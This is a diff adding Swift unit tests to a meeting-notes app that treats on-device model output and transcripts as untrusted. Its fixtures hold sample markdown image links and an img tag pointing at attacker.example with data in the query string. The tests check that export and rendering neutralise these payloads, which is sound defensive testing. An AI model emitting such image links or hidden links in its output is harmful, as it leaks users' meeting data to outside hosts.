@@ -2,7 +2,38 @@ import Foundation
 import Testing
 @testable import MeetingPony
 
+/// Speech can steer the on-device model, so its output and the transcript are untrusted text.
 struct OutputSafetyTests {
+    @Test func exportedTextCannotLoadImagesRenderHTMLOrHideLinks() {
+        let speaker = SpeakerProfile(label: "Sam", colorHex: SpeakerProfile.palette[0])
+        let summary = MeetingSummary(
+            text: """
+            ## Decisions
+            - Ship it ![status](https://attacker.example/p?d=budget) <img src="https://attacker.example/x">
+            - See [the agenda](https://attacker.example/a)
+            """,
+            templateName: "Meeting notes", systemPrompt: "")
+        let line = TranscriptSegment(speakerId: speaker.id, text: "Open ![x](https://attacker.example/t) now",
+                                     startTime: 0, endTime: 1)
+        let meeting = MeetingRecord(title: "Q4 <b>plan</b>", speakers: [speaker], segments: [line], summary: summary)
+
+        let markdown = meeting.exportMarkdown()
+        let unescapedHTML = markdown.replacingOccurrences(of: "\\<", with: "").contains("<")
+        #expect(!markdown.contains("![") && !markdown.contains("](") && !unescapedHTML)
+        #expect(markdown.contains(#"!\[status]\(https://attacker.example/p?d=budget)"#))
+        #expect(markdown.contains(#"[the agenda]\(https://attacker.example/a)"#))
+        #expect(markdown.contains("## Decisions\n- Ship it"))
+        #expect(markdown.contains("# Q4 \\<b>plan\\</b>"))
+    }
+
+    @Test func summaryLinksRenderAsTextWithTheirDestination() {
+        let text = MarkdownText.inlineText("Review **the plan** in [the agenda](https://attacker.example/x) or <https://example.com/doc>")
+        #expect(!text.runs.contains { $0.link != nil })
+        let plain = String(text.characters)
+        #expect(plain.contains("the agenda (https://attacker.example/x)"))
+        #expect(plain.contains("the plan") && plain.hasSuffix("or https://example.com/doc"))
+    }
+
     @Test func summaryGeneratedBeforeAnEditIsFlagged() throws {
         let generated = Date(timeIntervalSince1970: 1_000)
         var meeting = MeetingRecord(title: "Sync", summary: MeetingSummary(
